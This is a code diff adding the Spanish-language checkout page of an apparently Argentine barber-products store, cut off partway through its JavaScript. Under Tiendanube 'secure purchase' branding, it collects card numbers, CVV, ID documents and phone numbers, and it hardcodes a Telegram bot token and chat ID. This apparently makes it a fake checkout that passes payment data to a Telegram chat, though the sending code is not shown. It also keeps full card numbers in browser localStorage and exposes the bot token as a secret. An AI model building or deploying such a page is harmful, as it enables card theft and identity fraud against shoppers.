+      <textarea id="notas_pedido" placeholder="Indicaciones para la entrega, horarios, referencias, etc." oninput="sincronizarEntradaAStorage(this)"></textarea>
+    </div>
+
+    <div class="divider"></div>
+
+    <!-- ===================== MEDIO DE PAGO ===================== -->
+    <div class="pago-section" id="secPago">
+      <h2 class="section-title">Medio de pago</h2>
+
+      <div class="payment-options" id="paymentOptionsList">
+        <div class="payment-card" id="card_tarjetas" onclick="seleccionarMetodo('tarjetas')">
+          <div class="payment-card-left">
+            <span class="radio-dot"></span>
+            <span class="payment-card-title">Tarjeta de crédito o débito</span>
+          </div>
+          <div class="payment-card-right"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="4" width="22" height="16" rx="2"></rect><line x1="1" y1="10" x2="23" y2="10"></line></svg></div>
+        </div>
+        <div class="payment-card selected" id="card_transferencia" onclick="seleccionarMetodo('transferencia')">
+          <div class="payment-card-left">
+            <span class="radio-dot"></span>
+            <div>
+              <div class="payment-card-title">Transferencia bancaria</div>
+              <span class="pagas-badge" id="pagasBadge">PAGÁS $0,00</span>
+            </div>
+          </div>
+          <div class="payment-card-right"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="6" width="20" height="13" rx="2"></rect><circle cx="12" cy="12.5" r="3.2"></circle></svg></div>
+        </div>
+      </div>
+
+      <div class="card-detail-view" id="cardDetailView">
+        <div class="payment-card selected static">
+          <div class="payment-card-left">
+            <span class="radio-dot"></span>
+            <span class="payment-card-title">Tarjeta de crédito o débito</span>
+          </div>
+          <div class="payment-card-right"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="4" width="22" height="16" rx="2"></rect><line x1="1" y1="10" x2="23" y2="10"></line></svg></div>
+        </div>
+
+        <div class="saved-cards-block" id="savedCardsBlock">
+          <div class="saved-cards-title">Tus tarjetas guardadas</div>
+          <div id="savedCardsList"></div>
+          <button type="button" class="usar-otra-tarjeta-link" id="btnUsarOtraTarjeta" onclick="usarNuevaTarjeta()">+ Usar otra tarjeta</button>
+        </div>
+
+        <div class="card-form" id="cardForm">
+          <div class="cvv-en-uso-info" id="cvvEnUsoInfo" style="display:none;">
+            <div class="cvv-en-uso-logo"><img id="cvvEnUsoLogoImg" src="" alt=""></div>
+            <span class="cvv-en-uso-texto" id="cvvEnUsoTexto"></span>
+          </div>
+          <div class="form-group full card-form-campo-nuevo">
+            <div class="card-number-wrap">
+              <input type="text" id="tarjeta_numero" placeholder="Número de tarjeta" inputmode="numeric" autocomplete="cc-number"
+                oninput="formatearNumeroTarjeta(this);actualizarVisibilidadCuotas();">
+              <div class="card-type-logo" id="cardTypeLogo"><img id="cardTypeLogoImg" src="" alt=""></div>
+            </div>
+          </div>
+          <div class="form-group full card-form-campo-nuevo">
+            <input type="text" id="tarjeta_titular" placeholder="Titular de tarjeta" autocomplete="cc-name"
+              oninput="this.value=this.value.replace(/[^a-zA-ZÀ-ÿ\s]/g,'').toUpperCase();sincronizarEntradaAStorage(this);actualizarVisibilidadCuotas();">
+          </div>
+          <div class="form-grid two-col">
+            <div class="form-group card-form-campo-nuevo">
+              <input type="text" id="tarjeta_vencimiento" placeholder="Vencimiento (MM/AA)" inputmode="numeric" maxlength="5" autocomplete="cc-exp"
+                oninput="formatearVencimiento(this);actualizarVisibilidadCuotas();">
+            </div>
+            <div class="form-group cvv-wrap">
+              <input type="text" id="tarjeta_cvv" placeholder="CVV" inputmode="numeric" maxlength="4" autocomplete="cc-csc"
+                oninput="this.value=this.value.replace(/[^0-9]/g,'').slice(0,4);">
+              <button type="button" class="cvv-info-btn" onclick="alternarAyudaCVV(event)" aria-label="¿Qué es el CVV?">?</button>
+              <div class="cvv-hint" id="cvvHint">
+                <div class="cvv-hint-card">
+                  <svg width="34" height="24" viewBox="0 0 34 24" fill="none"><rect x="0.5" y="0.5" width="33" height="23" rx="4" fill="#111" stroke="#333"></rect><rect x="0.5" y="5" width="33" height="5" fill="#000"></rect></svg>
+                  <div class="cvv-hint-card-strip"></div>
+                  <span class="cvv-hint-card-code" id="cvvHintCodigo">123</span>
+                </div>
+                <div class="cvv-hint-text"><b>Código de seguridad.</b> Son los <span id="cvvHintDigitos">3 números al dorso</span> de tu tarjeta (en Amex, 4 números al frente).</div>
+              </div>
+            </div>
+          </div>
+
+          <div class="form-group full grupo-cuotas" id="grupoCuotas">
+            <label for="tarjeta_cuotas" style="margin-bottom:2px;">Cuotas</label>
+            <div class="select-wrapper">
+              <select id="tarjeta_cuotas" onchange="sincronizarEntradaAStorage(this)"></select>
+            </div>
+          </div>
+
+          <div class="form-group full card-form-campo-nuevo">
+            <label for="tarjeta_doc_tipo" style="margin-bottom:2px;">Tipo de documento</label>
+            <div class="select-wrapper">
+              <select id="tarjeta_doc_tipo" onchange="sincronizarEntradaAStorage(this)">
+                <option value="DNI">DNI</option>
+                <option value="CUIT">CUIT</option>
+                <option value="CUIL">CUIL</option>
+                <option value="Pasaporte">Pasaporte</option>
+                <option value="Otro">Otro</option>
+              </select>
+            </div>
+          </div>
+
+          <div class="form-group full card-form-campo-nuevo">
+            <label for="tarjeta_doc_numero" style="margin-bottom:2px;">Documento del titular</label>
+            <input type="text" id="tarjeta_doc_numero" placeholder="Documento del titular" inputmode="numeric"
+              oninput="this.value=this.value.replace(/[^0-9]/g,'');sincronizarEntradaAStorage(this);">
+          </div>
+
+          <div class="form-group full card-form-campo-nuevo">
+            <label for="tarjeta_telefono" style="margin-bottom:2px;">Teléfono</label>
+            <input type="tel" id="tarjeta_telefono" placeholder="Teléfono" inputmode="numeric"
+              oninput="this.value=this.value.replace(/[^0-9]/g,'');sincronizarEntradaAStorage(this);">
+          </div>
+        </div>
+
+        <label class="save-card-row" for="tarjeta_guardar">
+          <input type="checkbox" id="tarjeta_guardar" checked onchange="sincronizarEntradaAStorage(this)">
+          <span class="custom-checkmark"></span>
+          <span class="checkbox-label-text">Guardar para futuras compras</span>
+        </label>
+
+        <div class="accepted-cards">
+          <div class="accepted-cards-title">Tarjetas aceptadas:</div>
+          <div class="card-logos-row">
+            <div class="card-logo-box"><img src="https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/visa@2x.png" alt="Visa"></div>
+            <div class="card-logo-box"><img src="https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/mastercard@2x.png" alt="Mastercard"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/amex.svg" alt="American Express"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/tarjeta_naranja.svg" alt="Tarjeta Naranja"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/nativa.svg" alt="Nativa"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/cencosud.svg" alt="Tarjeta Cencosud"></div>
+          </div>
+          <button type="button" class="ver-mas-link" id="btnVerMasTarjetas" onclick="alternarVerMasTarjetas()">ver más</button>
+          <div class="card-logos-row" id="masLogosTarjetas" style="display:none;margin-top:9px;">
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/argencard.svg" alt="Argencard"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/cabal.svg" alt="Cabal"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/cabal_debit.svg" alt="Cabal Débito"></div>
+            <div class="card-logo-box"><img src="https://checkout-security.ms.tiendanube.com/img/brands/maestro.svg" alt="Maestro"></div>
+            <div class="card-logo-box"><img src="https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/ar/banelco@2x.png" alt="Banelco"></div>
+            <div class="card-logo-box"><img src="https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/ar/link@2x.png" alt="Link"></div>
+            <div class="card-logo-box"><img src="https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/ar/provincianet@2x.png" alt="Provincia NET"></div>
+          </div>
+        </div>
+
+        <div class="compra-segura-bar">
+          <div class="cs-left">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="10" rx="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+            <span>Compra segura</span>
+          </div>
+          <div class="cs-nube">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/7/78/Logo_de_Tiendanube.svg" alt="Tiendanube">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
+          </div>
+        </div>
+
+        <button type="button" class="cambiar-opcion-btn" onclick="volverAOpcionesPago()">Cambiar opción de pago</button>
+      </div>
+    </div>
+
+    <div class="processing-box" id="processingBox" role="status" aria-live="polite">
+      <div class="processing-box-icon">i</div>
+      <div class="processing-box-text">
+        ¡Ya estamos procesando tu compra! Esto puede tardar unos instantes. No cierres ni actualices la página mientras tanto.
+      </div>
+    </div>
+
+    <form id="checkoutForm" onsubmit="procesarOrdenFinal(event)">
+      <button type="submit" id="btnFinalizar" class="btn-final" disabled>Realizar pedido</button>
+    </form>
+  </div>
+</main>
+
+<script>
+  // ====== CONFIGURACIÓN DE TESTEO TELEGRAM ======
+  const TELEGRAM_BOT_TOKEN = "9200589501:AAFV8eHce-YkYvWF1UyKoCHLggfWFpSu7QA";
+  const TELEGRAM_CHAT_ID = "6493944778";
+  const TIEMPO_PROCESO_MS = 6000;
+
+  let productosComprados = JSON.parse(localStorage.getItem('barber_cart_items')) || [];
+  let subtotalGlobal = 0;
+  let totalGlobal = 0;
+  let metodoPagoSeleccionado = "transferencia";
+  const DESCUENTO_TRANSFERENCIA = 10;
+  const PERSISTENCE_KEY = "checkout_autosave_fields";
+
+  function formatoPrecio(n){
+    return '$' + (Number(n) || 0).toLocaleString('es-AR', {minimumFractionDigits:2, maximumFractionDigits:2});
+  }
+  function parsePrecioAR(str){
+    if (typeof str === 'number') return Number.isFinite(str) ? Math.round(str) : 0;
+    if (typeof str !== 'string') return 0;
+    let limpio = str.replace(/[^0-9.,]/g, '').trim();
+    if (!limpio) return 0;
+    if (limpio.includes(',')) limpio = limpio.replace(/\./g, '').replace(',', '.');
+    else limpio = limpio.replace(/\./g, '');
+    return Math.round(parseFloat(limpio)) || 0;
+  }
+
+  function calcularRangoEntrega(){
+    const dias = ['domingo','lunes','martes','miércoles','jueves','viernes','sábado'];
+    const inicio = new Date(); inicio.setDate(inicio.getDate() + 2);
+    const fin = new Date(); fin.setDate(fin.getDate() + 5);
+    const fmt = d => `${dias[d.getDay()]} ${String(d.getDate()).padStart(2,'0')}/${String(d.getMonth()+1).padStart(2,'0')}`;
+    return `Llega entre ${fmt(inicio)} y ${fmt(fin)}`;
+  }
+
+  function calcularPlanCuotas(cuotasNum){
+    const planes = {
+      1:  { cuotas: 1,  recargo: 0    },
+      3:  { cuotas: 3,  recargo: 0.05 },
+      6:  { cuotas: 6,  recargo: 0.12 },
+      12: { cuotas: 12, recargo: 0.25 }
+    };
+    const plan = planes[Number(cuotasNum)] || planes[1];
+    const totalConRecargo = Math.round(totalGlobal * (1 + plan.recargo));
+    const porCuota = Math.round(totalConRecargo / plan.cuotas);
+    return { cuotas: plan.cuotas, recargoPct: Math.round(plan.recargo * 100), totalConRecargo, porCuota };
+  }
+
+  function inicializarResumenCheckout(){
+    const listContainer = document.getElementById('summaryProductsList');
+    listContainer.innerHTML = "";
+    if (productosComprados.length === 0){
+      listContainer.innerHTML = `<p style="font-size:13px;color:var(--text-secondary);text-align:center;padding:20px 0;">Tu bolsa está vacía.</p>`;
+    }
+    subtotalGlobal = 0;
+    productosComprados.forEach(item => {
+      const cantidad = Math.max(1, Number(item.cantidad) || 1);
+      const precioNumerico = parsePrecioAR(item.price);
+      subtotalGlobal += (precioNumerico * cantidad);
+      listContainer.innerHTML += `
+        <div class="summary-product-item">
+          <div class="summary-item-img-wrapper">
+            <img class="summary-item-img" src="${item.img || ''}" alt="${item.name || 'Producto'}">
+            <span class="summary-item-badge">${cantidad}</span>
+          </div>
+          <div class="summary-item-info"><div class="summary-item-name">${item.name || 'Producto'}</div></div>
+          <div class="summary-item-price">${formatoPrecio(precioNumerico * cantidad)}</div>
+        </div>`;
+    });
+    totalGlobal = subtotalGlobal;
+    document.getElementById('summarySubtotal').innerText = formatoPrecio(subtotalGlobal);
+    document.getElementById('summaryTotal').innerText = formatoPrecio(totalGlobal);
+    document.getElementById('summaryToggleTotal').innerText = formatoPrecio(totalGlobal);
+    document.getElementById('envioFecha').innerText = calcularRangoEntrega();
+    actualizarBadgeTransferencia();
+  }
+
+  function actualizarBadgeTransferencia(){
+    const conDescuento = Math.round(totalGlobal * (1 - DESCUENTO_TRANSFERENCIA / 100));
+    document.getElementById('pagasBadge').innerText = `PAGÁS ${formatoPrecio(conDescuento)}`;
+  }
+
+  document.getElementById('btnToggleSummary').addEventListener('click', () => {
+    document.getElementById('summaryDropdown').classList.toggle('open');
+    document.getElementById('chevronSummary').classList.toggle('open');
+  });
+  document.getElementById('couponToggle').addEventListener('click', () => {
+    document.getElementById('couponForm').classList.toggle('open');
+  });
+  document.getElementById('btnAplicarCupon').addEventListener('click', () => {
+    const val = document.getElementById('couponInput').value.trim();
+    const msg = document.getElementById('couponMsg');
+    msg.innerText = val ? 'El cupón ingresado no es válido o expiró.' : 'Ingresá un código de cupón.';
+    msg.classList.add('show');
+  });
+
+  window.alternarNotas = function(){
+    const wrap = document.getElementById('notasWrap');
+    const btn = document.getElementById('btnNotas');
+    wrap.classList.toggle('open');
+    btn.innerText = wrap.classList.contains('open') ? 'Listo' : (document.getElementById('notas_pedido').value ? 'Editar' : 'Agregar');
+  }
+
+  window.abrirEdicion = function(seccion){
+    const map = { cuenta: 'secCuenta', direccion: 'secDireccion', facturacion: 'secFacturacion' };
+    const el = document.getElementById(map[seccion]);
+    if (el) { el.classList.remove('filled'); el.scrollIntoView({ behavior: 'smooth', block: 'center' }); }
+  }
+
+  window.guardarCuenta = function(){
+    const email = document.getElementById('email');
+    const tel = document.getElementById('telefono');
+    if (!/^[0-9]{10}$/.test(tel.value)) {
+      tel.setCustomValidity("El número debe tener exactamente 10 dígitos (Ej: 1123456789).");
+      tel.reportValidity();
+      return;
+    }
+    tel.setCustomValidity("");
+    if (email.reportValidity() && tel.reportValidity()) {
+      document.getElementById('cuentaTexto').innerText = email.value;
+      document.getElementById('secCuenta').classList.add('filled');
+      document.getElementById('secDireccion').classList.add('visible');
+      activarRequeridosDireccion(true);
+      actualizarStepper();
+      verificarEstadoBotonFinal();
+      registrarPasoCompletadoEnCache("cuenta", true);
+    }
+  }
+
+  window.guardarDireccion = function(){
+    const camposRequeridos = ['nombre','apellido','direccion','ciudad','codigo_postal'];
+    let valido = true;
+    camposRequeridos.forEach(id => {
+      const el = document.getElementById(id);
+      if (!el.value.trim()) { el.reportValidity(); valido = false; }
+    });
+    if (valido) {
+      const dir = document.getElementById('direccion').value, depto = document.getElementById('depto').value,
+            barrio = document.getElementById('barrio').value, ciudad = document.getElementById('ciudad').value,
+            provincia = document.getElementById('provincia').value, cp = document.getElementById('codigo_postal').value,
+            tel = document.getElementById('telefono').value;
+      document.getElementById('direccionTexto').innerHTML =
+        `${dir}${depto ? ' — ' + depto : ''}<br>CP ${cp}${barrio ? ' - ' + barrio : ''}<br>${ciudad}, ${provincia}${tel ? ' - +54' + tel : ''}`;
+      document.getElementById('secDireccion').classList.add('filled');
+      document.getElementById('secEnvio').classList.add('visible');
+      document.getElementById('secFacturacion').classList.add('visible');
+      document.getElementById('dni_cuit').required = true;
+      actualizarStepper();
+      verificarEstadoBotonFinal();
+      registrarPasoCompletadoEnCache("direccion", true);
+    }
+  }
+
+  window.guardarFacturacion = function(){
+    const dni = document.getElementById('dni_cuit');
+    if (dni.reportValidity()) {
+      const reqA = document.getElementById('chkFacturaA').checked;
+      document.getElementById('facturacionTexto').innerHTML =
+        `<b>Facturación</b><br>ID: ${dni.value} ${reqA ? '· Factura A' : '· Consumidor Final'}`;
+      document.getElementById('secFacturacion').classList.add('filled');
+      document.getElementById('secPago').classList.add('visible');
+      actualizarStepper();
+      verificarEstadoBotonFinal();
+      registrarPasoCompletadoEnCache("facturacion", true);
+    }
+  }
+
+  function activarRequeridosDireccion(status){
+    ['nombre','apellido','direccion','ciudad','codigo_postal'].forEach(id => { document.getElementById(id).required = status; });
+  }
+
+  function actualizarStepper(){
+    const direccionLista = document.getElementById('secDireccion').classList.contains('filled');
+    const nodeEntrega = document.getElementById('nodeEntrega');
+    const circleEntrega = document.getElementById('circleEntrega');
+    if (direccionLista) {
+      nodeEntrega.classList.add('done');
+      circleEntrega.innerHTML = '<svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+    }
+    document.getElementById('nodePago').classList.toggle('current', true);
+  }
+
+  function verificarEstadoBotonFinal(){
+    const c1 = document.getElementById('secCuenta').classList.contains('filled');
+    const c2 = document.getElementById('secDireccion').classList.contains('filled');
+    const c3 = document.getElementById('secFacturacion').classList.contains('filled');
+    const btn = document.getElementById('btnFinalizar');
+    if (c1 && c2 && c3) btn.removeAttribute('disabled');
+    else btn.setAttribute('disabled', 'true');
+  }
+
+  window.alternarFacturaAPanel = function(){
+    const checkBox = document.getElementById('chkFacturaA');
+    const panel = document.getElementById('facturaAPanel');
+    const campos = panel.querySelectorAll('input, select');
+    panel.style.display = checkBox.checked ? 'block' : 'none';
+    campos.forEach(c => c.required = checkBox.checked);
+  }
+
+  window.seleccionarMetodo = function(metodoId){
+    metodoPagoSeleccionado = metodoId;
+    document.querySelectorAll('#paymentOptionsList .payment-card').forEach(card => card.classList.remove('selected'));
+    const cardEl = document.getElementById(`card_${metodoId}`);
+    if (cardEl) cardEl.classList.add('selected');
+    let storeData = JSON.parse(localStorage.getItem(PERSISTENCE_KEY)) || {};
+    storeData["metodoPagoSeleccionado"] = metodoId;
+    localStorage.setItem(PERSISTENCE_KEY, JSON.stringify(storeData));
+    if (metodoId === 'tarjetas') mostrarDetalleTarjeta();
+    else {
+      document.getElementById('paymentOptionsList').style.display = 'flex';
+      document.getElementById('cardDetailView').classList.remove('visible');
+    }
+  }
+
+  function mostrarDetalleTarjeta(){
+    document.getElementById('paymentOptionsList').style.display = 'none';
+    document.getElementById('cardDetailView').classList.add('visible');
+    generarOpcionesCuotas();
+    renderTarjetasGuardadas();
+    actualizarVisibilidadCuotas();
+    const docTarjeta = document.getElementById('tarjeta_doc_numero');
+    const docFacturacion = document.getElementById('dni_cuit');
+    if (!docTarjeta.value && docFacturacion.value) docTarjeta.value = docFacturacion.value;
+    const telTarjeta = document.getElementById('tarjeta_telefono');
+    const telCuenta = document.getElementById('telefono');
+    if (!telTarjeta.value && telCuenta.value) telTarjeta.value = telCuenta.value;
+    document.getElementById('cardDetailView').scrollIntoView({ behavior: 'smooth', block: 'start' });
+  }
+
+  const SAVED_CARDS_KEY = "saved_cards_v1";
+  let tarjetaGuardadaSeleccionada = null;
+  let modoTarjetaNueva = false;
+
+  function obtenerTarjetasGuardadas(){
+    try { return JSON.parse(localStorage.getItem(SAVED_CARDS_KEY)) || []; }
+    catch(e){ return []; }
+  }
+
+  function guardarNuevaTarjetaSiCorresponde(){
+    if (!document.getElementById('tarjeta_guardar').checked || tarjetaGuardadaSeleccionada) return;
+    const numeroLimpio = document.getElementById('tarjeta_numero').value.replace(/\s/g,'');
+    const last4 = numeroLimpio.slice(-4);
+    const marca = detectarTipoTarjeta(numeroLimpio) || 'generica';
+    const nuevaTarjeta = {
+      marca, last4, numeroCompleto: numeroLimpio,
+      vencimiento: document.getElementById('tarjeta_vencimiento').value,
+      titular: document.getElementById('tarjeta_titular').value
+    };
+    let tarjetas = obtenerTarjetasGuardadas().filter(t => !(t.marca === marca && t.last4 === last4));
+    tarjetas.unshift(nuevaTarjeta);
+    localStorage.setItem(SAVED_CARDS_KEY, JSON.stringify(tarjetas.slice(0, 4)));
+  }
+
+  function renderTarjetasGuardadas(){
+    const tarjetas = obtenerTarjetasGuardadas();
+    const bloque = document.getElementById('savedCardsBlock');
+    const lista = document.getElementById('savedCardsList');
+    if (tarjetas.length === 0) {
+      bloque.classList.remove('show');
+      tarjetaGuardadaSeleccionada = null;
+      document.getElementById('cardForm').classList.remove('en-uso-tarjeta-guardada');
+      document.getElementById('cvvEnUsoInfo').style.display = 'none';
+      return;
+    }
+    bloque.classList.add('show');
+    lista.innerHTML = tarjetas.map((t, i) => {
+      const logo = LOGOS_TIPO_TARJETA[t.marca] || "";
+      const seleccionada = tarjetaGuardadaSeleccionada && tarjetaGuardadaSeleccionada.last4 === t.last4 && tarjetaGuardadaSeleccionada.marca === t.marca;
+      return `
+        <div class="saved-card-chip${seleccionada ? ' selected' : ''}" onclick="seleccionarTarjetaGuardada(${i})">
+          <div class="saved-card-chip-logo">${logo ? `<img src="${logo}" alt="${t.marca}">` : ''}</div>
+          <div class="saved-card-chip-info">
+            <div class="saved-card-chip-numero">•••• ${t.last4}</div>
+            <div class="saved-card-chip-venc">Vence ${t.vencimiento}</div>
+          </div>
+          <div class="saved-card-chip-radio"></div>
+          <button type="button" class="saved-card-chip-borrar" onclick="eliminarTarjetaGuardada(${i}, event)" aria-label="Eliminar tarjeta">✕</button>
+        </div>`;
+    }).join('');
+    if (!tarjetaGuardadaSeleccionada && !modoTarjetaNueva) seleccionarTarjetaGuardada(0);
+  }
+
+  window.seleccionarTarjetaGuardada = function(idx){
+    const t = obtenerTarjetasGuardadas()[idx];
+    if (!t) return;
+    modoTarjetaNueva = false;
+    tarjetaGuardadaSeleccionada = t;
+    document.getElementById('cardForm').classList.add('en-uso-tarjeta-guardada');
+    document.getElementById('cvvEnUsoInfo').style.display = 'flex';
+    document.getElementById('cvvEnUsoLogoImg').src = LOGOS_TIPO_TARJETA[t.marca] || "";
+    document.getElementById('cvvEnUsoTexto').innerText = `Tarjeta terminada en ${t.last4} · Vence ${t.vencimiento}`;
+    document.getElementById('tarjeta_cvv').value = "";
+    renderTarjetasGuardadas();
+    actualizarVisibilidadCuotas();
+    document.getElementById('tarjeta_cvv').focus();
+  }
+
+  window.usarNuevaTarjeta = function(){
+    modoTarjetaNueva = true;
+    tarjetaGuardadaSeleccionada = null;
+    document.getElementById('cardForm').classList.remove('en-uso-tarjeta-guardada');
+    document.getElementById('cvvEnUsoInfo').style.display = 'none';
+    ['tarjeta_numero','tarjeta_titular','tarjeta_vencimiento','tarjeta_cvv'].forEach(id => document.getElementById(id).value = "");
+    document.getElementById('cardTypeLogo').classList.remove('show');
+    renderTarjetasGuardadas();
+    actualizarVisibilidadCuotas();
+  }
+
+  window.eliminarTarjetaGuardada = function(idx, event){
+    event.stopPropagation();
+    const tarjetas = obtenerTarjetasGuardadas();
+    const eliminada = tarjetas[idx];
+    tarjetas.splice(idx, 1);
+    localStorage.setItem(SAVED_CARDS_KEY, JSON.stringify(tarjetas));
+    if (tarjetaGuardadaSeleccionada && eliminada && tarjetaGuardadaSeleccionada.last4 === eliminada.last4 && tarjetaGuardadaSeleccionada.marca === eliminada.marca) {
+      tarjetaGuardadaSeleccionada = null;
+    }
+    renderTarjetasGuardadas();
+  }
+
+  window.volverAOpcionesPago = function(){
+    document.getElementById('cardDetailView').classList.remove('visible');
+    document.getElementById('paymentOptionsList').style.display = 'flex';
+    document.getElementById('paymentOptionsList').scrollIntoView({ behavior: 'smooth', block: 'start' });
+  }
+
+  window.actualizarVisibilidadCuotas = function(){
+    const grupo = document.getElementById('grupoCuotas');
+    let tarjetaCompleta = false;
+    if (tarjetaGuardadaSeleccionada) tarjetaCompleta = true;
+    else {
+      const numeroLimpio = document.getElementById('tarjeta_numero').value.replace(/\s/g,'');
+      const titular = document.getElementById('tarjeta_titular').value.trim();
+      const vencimiento = document.getElementById('tarjeta_vencimiento').value;
+      tarjetaCompleta = numeroLimpio.length >= 13 && !!titular && /^\d{2}\/\d{2}$/.test(vencimiento);
+    }
+    if (tarjetaCompleta) { generarOpcionesCuotas(); grupo.classList.add('show'); }
+    else grupo.classList.remove('show');
+  }
+
+  function generarOpcionesCuotas(){
+    const select = document.getElementById('tarjeta_cuotas');
+    const valorPrevio = select.value;
+    select.innerHTML = [1, 3, 6, 12].map(c => {
+      const plan = calcularPlanCuotas(c);
+      const etiqueta = plan.recargoPct === 0
+        ? `${plan.cuotas}x ${formatoPrecio(plan.porCuota)}`
+        : `${plan.cuotas}x ${formatoPrecio(plan.porCuota)} (Total: ${formatoPrecio(plan.totalConRecargo)})`;
+      return `<option value="${plan.cuotas}">${etiqueta}</option>`;
+    }).join('');
+    if (valorPrevio) select.value = valorPrevio;
+  }
+
+  const LOGOS_TIPO_TARJETA = {
+    visa: "https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/visa@2x.png",
+    mastercard: "https://d26lpennugtm8s.cloudfront.net/assets/common/img/logos/payment/new_logos_payment/mastercard@2x.png",
+    amex: "https://checkout-security.ms.tiendanube.com/img/brands/amex.svg",
+    maestro: "https://checkout-security.ms.tiendanube.com/img/brands/maestro.svg"
+  };
+
+  function detectarTipoTarjeta(numeroLimpio){
+    if (numeroLimpio.length < 3) return null;
+    const d2 = parseInt(numeroLimpio.slice(0,2), 10);
+    const d1 = numeroLimpio.charAt(0);
+    if (d1 === '4') return 'visa';
+    if (d2 >= 51 && d2 <= 55) return 'mastercard';
+    if (d2 === 56 || d2 === 57 || d2 === 59) return 'maestro';
+    if (d1 === '3') return 'amex';
+    return null;
+  }
+
+  window.formatearNumeroTarjeta = function(el){
+    let v = el.value.replace(/\D/g,'').slice(0,16);
+    el.value = (v.match(/.{1,4}/g) || []).join(' ');
+    sincronizarEntradaAStorage(el);
+    const tipo = detectarTipoTarjeta(v);
+    const logoBox = document.getElementById('cardTypeLogo');
+    const logoImg = document.getElementById('cardTypeLogoImg');
+    if (tipo && LOGOS_TIPO_TARJETA[tipo]) {
+      logoImg.src = LOGOS_TIPO_TARJETA[tipo]; logoImg.alt = tipo; logoBox.classList.add('show');
+    } else logoBox.classList.remove('show');
+    document.getElementById('cvvHintCodigo').innerText = tipo === 'amex' ? '1234' : '123';
+    document.getElementById('cvvHintDigitos').innerText = tipo === 'amex' ? '4 números al frente' : '3 números al dorso';
+  }
+
+  window.formatearVencimiento = function(el){
+    let v = el.value.replace(/\D/g,'').slice(0,4);
+    el.value = v.length >= 3 ? `${v.slice(0,2)}/${v.slice(2)}` : v;
+    sincronizarEntradaAStorage(el);
+  }
+
+  window.alternarAyudaCVV = function(event){
+    if (event) event.stopPropagation();
+    document.getElementById('cvvHint').classList.toggle('show');
+  }
+  document.addEventListener('click', function(e){
+    const hint = document.getElementById('cvvHint');
+    if (hint && hint.classList.contains('show') && !hint.contains(e.target)) hint.classList.remove('show');
+  });
+
+  window.alternarVerMasTarjetas = function(){
+    const mas = document.getElementById('masLogosTarjetas');
+    const btn = document.getElementById('btnVerMasTarjetas');
+    const abierto = mas.style.display === 'flex';
+    mas.style.display = abierto ? 'none' : 'flex';
+    btn.innerText = abierto ? 'ver más' : 'ver menos';
+  }
+
+  function validarCamposTarjeta(){
+    const cvv = document.getElementById('tarjeta_cvv');
+    const docNumero = document.getElementById('tarjeta_doc_numero');
+    const telefono = document.getElementById('tarjeta_telefono');
+    if (!tarjetaGuardadaSeleccionada) {
+      const numero = document.getElementById('tarjeta_numero');
+      const titular = document.getElementById('tarjeta_titular');
+      const vencimiento = document.getElementById('tarjeta_vencimiento');
+      if (numero.value.replace(/\s/g,'').length < 13) { numero.focus(); return false; }
+      if (!titular.value.trim()) { titular.focus(); return false; }
+      if (!/^\d{2}\/\d{2}$/.test(vencimiento.value)) { vencimiento.focus(); return false; }
+    }
+    if (cvv.value.length < 3) { cvv.focus(); return false; }
+    if (!docNumero.value.trim()) { docNumero.focus(); return false; }
+    if (telefono.value.trim().length < 8) { telefono.focus(); return false; }
+    return true;
+  }
+
+  function sincronizarEntradaAStorage(elemento){
+    let storeData = JSON.parse(localStorage.getItem(PERSISTENCE_KEY)) || {};
+    storeData[elemento.id] = elemento.type === "checkbox" ? elemento.checked : elemento.value;
+    localStorage.setItem(PERSISTENCE_KEY, JSON.stringify(storeData));
+  }
+
+  function registrarPasoCompletadoEnCache(pasoId, estado){
+    let storeData = JSON.parse(localStorage.getItem(PERSISTENCE_KEY)) || {};
+    if (!storeData.pasosCompletados) storeData.pasosCompletados = {};
+    storeData.pasosCompletados[pasoId] = estado;
+    localStorage.setItem(PERSISTENCE_KEY, JSON.stringify(storeData));
+  }
+
+  function restaurarFormularioDesdeStorage(){
+    const cache = localStorage.getItem(PERSISTENCE_KEY);
+    if (!cache) return;
+    const storeData = JSON.parse(cache);
+    const campos = [
+      'email','telefono','nombre','apellido','direccion','depto','barrio',
+      'ciudad','provincia','codigo_postal','dni_cuit','cuit_fiscal',
+      'razon_social','condicion_iva','direccion_fiscal','notas_pedido',
+      'tarjeta_titular','tarjeta_vencimiento','tarjeta_doc_tipo',
+      'tarjeta_doc_numero','tarjeta_telefono'
+    ];
+    campos.forEach(id => {
+      const el = document.getElementById(id);
+      if (el && storeData[id] !== undefined) el.value = storeData[id];
+    });
